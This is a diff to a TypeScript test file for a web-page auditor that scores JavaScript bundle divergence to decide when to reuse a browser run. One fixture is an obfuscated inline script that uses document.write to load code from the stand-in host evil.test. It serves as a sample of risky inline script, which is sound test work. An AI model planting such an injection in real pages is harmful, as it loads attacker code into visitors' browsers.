@@ -1,6 +1,6 @@
 import type { CdpSessionTransport } from '../../src/types.js'
 import { describe, expect, it } from 'vitest'
-import { computeJsFingerprint, createBrowserLayer, extractBundleProfile, matchBundleVerdict } from '../../src/browser.js'
+import { computeBundleDiffScore, computeJsFingerprint, createBrowserLayer, extractBundleProfile, matchBundleVerdict } from '../../src/browser.js'
 import { createAuditor } from '../../src/index.js'
 
 interface MockPageSpec {
@@ -238,10 +238,12 @@ describe('two-layer auditor with explicit layer control and JS-fingerprint dedup
   const spaPage = `${origin}/app`
   const sharedJs = `${origin}/assets/app.js`
   const pricingJs = `${origin}/assets/pricing.js`
+  const checkoutJs = `${origin}/assets/checkout.js`
+  const stripeJs = 'https://js.stripe.com/v3/stripe.js'
 
   const html1 = makeDoc('Docs 1', [sharedJs])
   const html2 = makeDoc('Docs 2', [sharedJs])
-  const html3 = makeDoc('Pricing', [sharedJs, pricingJs])
+  const html3 = makeDoc('Pricing', [sharedJs, pricingJs, checkoutJs, stripeJs])
   const spaShellHtml = `<!DOCTYPE html><html lang="en"><head><meta charset="utf-8"><title>App</title><script type="module" src="${sharedJs}"></script></head><body><div id="app"></div></body></html>`
   const spaHydratedHtml = makeDoc('Hydrated App', [sharedJs], '<p>Hydrated client content rendered in browser.</p>')
 
@@ -255,7 +257,7 @@ describe('two-layer auditor with explicit layer control and JS-fingerprint dedup
       return new Response(html3, { headers: { 'content-type': 'text/html; charset=utf-8' } })
     if (url === spaPage)
       return new Response(spaShellHtml, { headers: { 'content-type': 'text/html; charset=utf-8' } })
-    if (url === sharedJs || url === pricingJs)
+    if (url === sharedJs || url === pricingJs || url === checkoutJs || url === stripeJs)
       return new Response('console.log("ok")', { headers: { 'content-type': 'application/javascript', 'cache-control': 'public, max-age=31536000' } })
     if (url.endsWith('/robots.txt'))
       return new Response('User-agent: *\nAllow: /\n', { headers: { 'content-type': 'text/plain' } })
@@ -761,7 +763,7 @@ describe('two-layer auditor with explicit layer control and JS-fingerprint dedup
       .toBe(computeJsFingerprint('https://example.com/e', withOrigUrl, manifest))
   })
 
-  it('matches Next.js core-bundle route chunks via fuzzy overlap while rejecting 3P mismatches and +29 chunk spikes', () => {
+  it('matches Next.js core-bundle route chunks via continuous diff score while rejecting disjoint apps and strict 3P/chunk spikes', () => {
     const origin = 'https://next-fuzzy.test'
     const sharedChunks = Array.from({ length: 6 }, (_, i) => `${origin}/_next/static/chunks/shared-${i}.js`)
     const homeManifest = { stylesheetUrls: [], scriptUrls: [...sharedChunks, `${origin}/_next/static/chunks/home.js`], imageUrls: [], preloadUrls: [] }
@@ -773,11 +775,18 @@ describe('two-layer auditor with explicit layer control and JS-fingerprint dedup
       imageUrls: [],
       preloadUrls: [],
     }
+    const disjointManifest = {
+      stylesheetUrls: [],
+      scriptUrls: [`${origin}/dashboard/app.js`, `${origin}/dashboard/charts.js`],
+      imageUrls: [],
+      preloadUrls: [],
+    }
 
     const homeProfile = extractBundleProfile(`${origin}/`, makeDoc('Home', []), homeManifest)
     const docsProfile = extractBundleProfile(`${origin}/docs`, makeDoc('Docs', []), docsManifest)
     const adTechProfile = extractBundleProfile(`${origin}/blog`, makeDoc('Blog', []), adTechManifest)
     const spikeProfile = extractBundleProfile(`${origin}/ai-gateway`, makeDoc('AI', []), spikeManifest)
+    const disjointProfile = extractBundleProfile(`${origin}/dashboard`, makeDoc('Dashboard', []), disjointManifest)
 
     const homeVerdict = {
       jsFingerprint: 'fp-home',
@@ -795,12 +804,17 @@ describe('two-layer auditor with explicit layer control and JS-fingerprint dedup
       profile: homeProfile,
     }
 
-    // Matches Next.js route chunk diff (6/8 = 0.75 Jaccard, 1 new chunk)
+    // Matches Next.js route chunk diff (6/8 = 0.75 Jaccard, 1 new framework chunk)
     expect(matchBundleVerdict(docsProfile, [homeVerdict], { elementCount: 140 })).toBe(homeVerdict)
-    // Rejects third-party ad-tech script addition
-    expect(matchBundleVerdict(adTechProfile, [homeVerdict], { elementCount: 140 })).toBeUndefined()
-    // Rejects +29 chunk spike
-    expect(matchBundleVerdict(spikeProfile, [homeVerdict], { elementCount: 140 })).toBeUndefined()
+    // 1 extra 3P tag scores noticeably higher than clean framework diff and is rejected under stricter threshold
+    const docsScore = computeBundleDiffScore(docsProfile, homeVerdict, { elementCount: 140 })
+    const adTechScore = computeBundleDiffScore(adTechProfile, homeVerdict, { elementCount: 140 })
+    expect(adTechScore).toBeGreaterThan(docsScore)
+    expect(matchBundleVerdict(adTechProfile, [homeVerdict], { elementCount: 140, scriptDiffThreshold: 0.15 })).toBeUndefined()
+    // Rejects +29 chunk spike at pre-check (no elementCount) and rejects disjoint sub-apps even with matching DOM
+    expect(matchBundleVerdict(spikeProfile, [homeVerdict])).toBeUndefined()
+    expect(computeBundleDiffScore(disjointProfile, homeVerdict, { elementCount: 120 })).toBeGreaterThanOrEqual(0.75)
+    expect(matchBundleVerdict(disjointProfile, [homeVerdict], { elementCount: 120 })).toBeUndefined()
   })
 
   it('cancels auditUrl immediately when AbortSignal is aborted', async () => {
@@ -989,6 +1003,257 @@ describe('two-layer auditor with explicit layer control and JS-fingerprint dedup
     const rB1 = await auditor.auditUrl(pageB1)
     expect(rB1.layer).toBe('browser')
     expect(mock.fetchEnableCalls.length).toBe(fetchEnableBeforeB)
+
+    await auditor.close()
+  })
+
+  it('scores bundle divergence continuously across identical, framework chunks, 3P tags, inline blobs, disjoint apps, and extreme DOM ratios', () => {
+    const origin = 'https://diff-score.test'
+    const baseManifest = {
+      stylesheetUrls: [],
+      scriptUrls: [
+        `${origin}/_next/static/chunks/shared-1.js`,
+        `${origin}/_next/static/chunks/shared-2.js`,
+        `${origin}/_next/static/chunks/home.js`,
+      ],
+      imageUrls: [],
+      preloadUrls: [],
+    }
+    const baseProfile = extractBundleProfile(`${origin}/`, makeDoc('Home', []), baseManifest)
+    const makeVerdict = (overrides: Partial<{
+      elementCount: number
+      tbtMs: number | null
+      profile: ReturnType<typeof extractBundleProfile>
+    }> = {}) => ({
+      jsFingerprint: 'fp-base',
+      sourceUrl: `${origin}/`,
+      elementCount: overrides.elementCount ?? 200,
+      formFactor: 'mobile' as const,
+      deprecations: [],
+      thirdPartyCookies: [],
+      consoleErrors: [],
+      inspectorIssues: [],
+      geoOnStart: false,
+      notifOnStart: false,
+      tbtMs: overrides.tbtMs !== undefined ? overrides.tbtMs : 120,
+      cls: 0,
+      profile: overrides.profile ?? baseProfile,
+    })
+
+    // 1. Identical profile + similar DOM -> 0
+    expect(computeBundleDiffScore(baseProfile, makeVerdict(), { elementCount: 200 })).toBe(0)
+
+    // 2. Framework chunk diff receives the 0.45 framework discount
+    const routeProfile = extractBundleProfile(`${origin}/docs`, makeDoc('Docs', []), {
+      stylesheetUrls: [],
+      scriptUrls: [
+        `${origin}/_next/static/chunks/shared-1.js`,
+        `${origin}/_next/static/chunks/shared-2.js`,
+        `${origin}/_next/static/chunks/docs.js`,
+      ],
+      imageUrls: [],
+      preloadUrls: [],
+    })
+    const routeScore = computeBundleDiffScore(routeProfile, makeVerdict(), { elementCount: 220 })
+    expect(routeScore).toBeGreaterThan(0)
+    expect(routeScore).toBeLessThan(0.15)
+
+    // 3. 1 extra 3P tag increases score cleanly above framework-only diff
+    const extraTpProfile = extractBundleProfile(`${origin}/blog`, makeDoc('Blog', []), {
+      stylesheetUrls: [],
+      scriptUrls: [...baseManifest.scriptUrls, 'https://analytics.vendor.test/tag.js'],
+      imageUrls: [],
+      preloadUrls: [],
+    })
+    const tpScore = computeBundleDiffScore(extraTpProfile, makeVerdict(), { elementCount: 200 })
+    expect(tpScore).toBeGreaterThan(routeScore)
+    expect(tpScore).toBeLessThan(0.35)
+
+    // 4. Disjoint 1P sub-app hits >= 0.75 dominance floor
+    const disjointProfile = extractBundleProfile(`${origin}/app`, makeDoc('App', []), {
+      stylesheetUrls: [],
+      scriptUrls: [`${origin}/static/admin-bundle.js`],
+      imageUrls: [],
+      preloadUrls: [],
+    })
+    expect(computeBundleDiffScore(disjointProfile, makeVerdict(), { elementCount: 200 })).toBeGreaterThanOrEqual(0.75)
+
+    // 5. Inline config blob avoids double-counting page-only vs candidate-only bytes, while risky inline applies 0.55 base
+    const blobA = `window.__cfg = { a: 1, ${'k:1,'.repeat(1000)} };`
+    const blobB = `window.__cfg = { b: 2, z: 3, ${'m:2,'.repeat(1000)} };`
+    const riskyBlob = `document.write('<scr' + 'ipt src="https://evil.test/x.js"></scr' + 'ipt>');`
+    const inlineProfileA = extractBundleProfile(`${origin}/a`, `${makeDoc('A', [])}<script>${blobA}</script>`, baseManifest)
+    const inlineProfileB = extractBundleProfile(`${origin}/b`, `${makeDoc('B', [])}<script>${blobB}</script>`, baseManifest)
+    const riskyProfile = extractBundleProfile(`${origin}/c`, `${makeDoc('C', [])}<script>${riskyBlob}</script>`, baseManifest)
+    const inlineVerdictA = makeVerdict({ profile: inlineProfileA })
+    // effInlineBytes = max(pageOnly, candOnly) ≈ 4020 bytes -> bytesNorm ≈ 0.245 -> pre-check score ≈ 0.15 * 0.245 / 0.80 ≈ 0.046
+    const safeInlineScore = computeBundleDiffScore(inlineProfileB, inlineVerdictA)
+    expect(safeInlineScore).toBeGreaterThan(0.03)
+    expect(safeInlineScore).toBeLessThan(0.07)
+    // Risky inline gets >= 0.55 inlineScore -> pre-check score >= 0.15 * 0.55 / 0.80 ≈ 0.103
+    const riskyInlineScore = computeBundleDiffScore(riskyProfile, inlineVerdictA)
+    expect(riskyInlineScore).toBeGreaterThan(safeInlineScore)
+    expect(riskyInlineScore).toBeGreaterThanOrEqual(0.10)
+
+    // 6. Extreme DOM ratio (>= 5x): triggers >= 0.55 floor when TBT >= 50ms, but guarded when lowTbtSafe (< 50ms) + clean scripts
+    expect(computeBundleDiffScore(baseProfile, makeVerdict({ elementCount: 200, tbtMs: 120 }), { elementCount: 1100 })).toBeGreaterThanOrEqual(0.55)
+    expect(computeBundleDiffScore(baseProfile, makeVerdict({ elementCount: 200, tbtMs: 20 }), { elementCount: 1100 })).toBeLessThan(0.15)
+  })
+
+  it('classifies BBC core/bundle-component and Ars Technica content-hashed CDN scripts as first-party framework chunks', () => {
+    const cdnManifest = {
+      stylesheetUrls: [],
+      scriptUrls: [
+        'https://static.files.bbci.co.uk/core/bundle-component-header.0123456789abcdef0123.js',
+        'https://cdn.arstechnica.net/wp-content/themes/ars/assets/js/app.0123456789abcdef.js',
+        'https://cdn.arstechnica.net/assets/chunk-ab-12-cd.mjs',
+        'https://cdn.permutive.com/sdk.js',
+      ],
+      imageUrls: [],
+      preloadUrls: [],
+    }
+    const profile = extractBundleProfile('https://www.bbc.com/news/articles/c123', makeDoc('Article', []), cdnManifest)
+    expect(profile.firstPartyScripts).toEqual([
+      'https://cdn.arstechnica.net/assets/chunk-ab-12-cd.mjs',
+      'https://cdn.arstechnica.net/wp-content/themes/ars/assets/js/app.0123456789abcdef.js',
+      'https://static.files.bbci.co.uk/core/bundle-component-header.0123456789abcdef0123.js',
+    ])
+    expect(profile.thirdPartyScripts).toEqual(['https://cdn.permutive.com/sdk.js'])
+  })
+
+  it('coalesces concurrent post-L1 DOM-ratio misses into a single extra Chrome run instead of stampeding', async () => {
+    const origin = 'https://post-l1-coalesce.test'
+    const sharedJs = `${origin}/assets/app.js`
+    const homeUrl = `${origin}/`
+    const siblingUrls = Array.from({ length: 5 }, (_, i) => `${origin}/article-${i + 1}`)
+    const hugeBlocks = Array.from({ length: 60 }, (_, i) => `<section><h2>Section ${i}</h2><p>Paragraph ${i} content.</p></section>`).join('')
+    const homeHtml = makeDoc('Huge Home', [sharedJs], hugeBlocks)
+    const siblingHtmlByUrl = Object.fromEntries(siblingUrls.map((u, i) => [u, makeDoc(`Article ${i + 1}`, [sharedJs])]))
+
+    const mockFetch: typeof fetch = async (input) => {
+      const u = String(input)
+      if (u === homeUrl)
+        return new Response(homeHtml, { headers: { 'content-type': 'text/html' } })
+      if (siblingHtmlByUrl[u])
+        return new Response(siblingHtmlByUrl[u], { headers: { 'content-type': 'text/html' } })
+      if (u === sharedJs)
+        return new Response('console.log("app")', { headers: { 'content-type': 'application/javascript' } })
+      return new Response('', { status: 404 })
+    }
+
+    const pages: Record<string, MockPageSpec> = {
+      [homeUrl]: {
+        html: homeHtml,
+        longTasks: [{ start: 450, duration: 200 }], // tbtMs = 150 (>= 50, so NOT lowTbtSafe)
+        subresources: [{ url: sharedJs, type: 'Script', body: 'console.log("app")', contentType: 'application/javascript' }],
+      },
+      ...Object.fromEntries(siblingUrls.map(u => [u, {
+        html: siblingHtmlByUrl[u]!,
+        longTasks: [{ start: 450, duration: 80 }], // tbtMs = 30
+        subresources: [{ url: sharedJs, type: 'Script', body: 'console.log("app")', contentType: 'application/javascript' }],
+      }])),
+    }
+    const mock = createMockCdpTransport(pages)
+    const auditor = createAuditor({
+      fetch: mockFetch,
+      browser: createBrowserLayer(mock.transport, { quietMs: 5 }),
+      layer: 'auto',
+    })
+
+    // 1. Warm anchor verdict on huge homepage (elementCount >> small article)
+    const rHome = await auditor.auditUrl(homeUrl)
+    expect(rHome.layer).toBe('browser')
+    expect(mock.navigations).toEqual([homeUrl])
+
+    // 2. Launch 5 small-DOM siblings concurrently: all fail DOM ratio vs `/` after L1,
+    //    but post-L1 coalescing runs Chrome only ONCE for the smaller DOM tier!
+    const siblingResults = await Promise.all(siblingUrls.map(u => auditor.auditUrl(u)))
+    expect(mock.navigations).toHaveLength(2)
+    expect(siblingResults.filter(r => r.layer === 'browser')).toHaveLength(1)
+    expect(siblingResults.filter(r => r.layer === 'hybrid-deduped')).toHaveLength(4)
+    for (const r of siblingResults)
+      expect(r.lhr.audits['total-blocking-time']?.numericValue).toBe(30)
+
+    await auditor.close()
+  })
+
+  it('enforces maxBrowserRunsPerOrigin with nearest-verdict fallback while allowing emptySpaShell and explicit layer: browser bypasses', async () => {
+    const origin = 'https://budget-cap.test'
+    const pagesDef = [
+      { url: `${origin}/p1`, script: `${origin}/bundles/app-1.js`, tbt: 110, cls: 0.01 },
+      { url: `${origin}/p2`, script: `${origin}/bundles/app-2.js`, tbt: 160, cls: 0.02 },
+      { url: `${origin}/p3`, script: `${origin}/bundles/app-3.js`, tbt: 210, cls: 0.03 },
+      { url: `${origin}/p4`, script: `${origin}/bundles/app-4.js`, tbt: 260, cls: 0.04 },
+    ]
+    const spaUrl = `${origin}/csr-app`
+    const spaShellHtml = `<!doctype html><html lang="en"><head><meta charset="utf-8"><title>SPA</title><script src="${origin}/bundles/spa.js"></script></head><body><div id="root"></div></body></html>`
+    const spaHydratedHtml = makeDoc('Hydrated SPA', [`${origin}/bundles/spa.js`])
+    const hugeBlocks = Array.from({ length: 60 }, (_, i) => `<section><h2>Block ${i}</h2><p>Extra content ${i}.</p></section>`).join('')
+    const htmlByUrl: Record<string, string> = {
+      [pagesDef[0]!.url]: makeDoc('Page 1', [pagesDef[0]!.script]),
+      [pagesDef[1]!.url]: makeDoc('Page 2', [pagesDef[1]!.script]),
+      // Give p3 a huge DOM (>5x p1/p2) to prove budget fallback applies TBT with domRatioThreshold: Infinity
+      [pagesDef[2]!.url]: makeDoc('Page 3', [pagesDef[2]!.script], hugeBlocks),
+      [pagesDef[3]!.url]: makeDoc('Page 4', [pagesDef[3]!.script]),
+      [spaUrl]: spaShellHtml,
+    }
+
+    const mockFetch: typeof fetch = async (input) => {
+      const u = String(input)
+      if (htmlByUrl[u])
+        return new Response(htmlByUrl[u], { headers: { 'content-type': 'text/html' } })
+      if (u.endsWith('.js'))
+        return new Response('console.log("ok")', { headers: { 'content-type': 'application/javascript' } })
+      return new Response('', { status: 404 })
+    }
+
+    const cdpPages: Record<string, MockPageSpec> = {
+      ...Object.fromEntries(pagesDef.map(p => [p.url, {
+        html: htmlByUrl[p.url]!,
+        cls: p.cls,
+        longTasks: [{ start: 450, duration: p.tbt + 50 }],
+      }])),
+      [spaUrl]: { html: spaHydratedHtml, cls: 0, longTasks: [] },
+    }
+
+    const mock = createMockCdpTransport(cdpPages)
+    const auditor = createAuditor({
+      fetch: mockFetch,
+      browser: createBrowserLayer(mock.transport, { quietMs: 0 }),
+      layer: 'auto',
+      maxBrowserRunsPerOrigin: 2,
+    })
+
+    const r1 = await auditor.auditUrl(pagesDef[0]!.url)
+    const r2 = await auditor.auditUrl(pagesDef[1]!.url)
+    const r3 = await auditor.auditUrl(pagesDef[2]!.url)
+    const r4 = await auditor.auditUrl(pagesDef[3]!.url)
+
+    expect(r1.layer).toBe('browser')
+    expect(r2.layer).toBe('browser')
+    // Pages 3 and 4 hit the 2-run origin budget -> nearest-verdict fallback without launching Chrome!
+    expect(r3.layer).toBe('hybrid-deduped')
+    expect(r3.browserProvenance?.budgetFallback).toBe(true)
+    expect(r3.browserProvenance?.scriptDiffScore).toBeGreaterThanOrEqual(0.75)
+    expect([110, 160]).toContain(r3.lhr.audits['total-blocking-time']?.numericValue)
+    expect(r4.layer).toBe('hybrid-deduped')
+    expect(r4.browserProvenance?.budgetFallback).toBe(true)
+    expect(mock.navigations).toEqual([pagesDef[0]!.url, pagesDef[1]!.url])
+
+    // Empty SPA shell bypasses the origin budget and renders in Chrome
+    const rSpa = await auditor.auditUrl(spaUrl)
+    expect(rSpa.layer).toBe('browser')
+    expect(mock.navigations).toEqual([pagesDef[0]!.url, pagesDef[1]!.url, spaUrl])
+
+    // Explicit layer: 'browser' always bypasses the origin budget
+    const r4Explicit = await auditor.auditUrl(pagesDef[3]!.url, { layer: 'browser' })
+    expect(r4Explicit.layer).toBe('browser')
+    expect(mock.navigations).toEqual([pagesDef[0]!.url, pagesDef[1]!.url, spaUrl, pagesDef[3]!.url])
+
+    // Per-call maxBrowserRunsPerOrigin: Infinity disables the budget cap
+    const r3Uncapped = await auditor.auditUrl(pagesDef[2]!.url, { maxBrowserRunsPerOrigin: Number.POSITIVE_INFINITY })
+    expect(r3Uncapped.layer).toBe('browser')
+    expect(mock.navigations).toHaveLength(5)
 
     await auditor.close()
   })
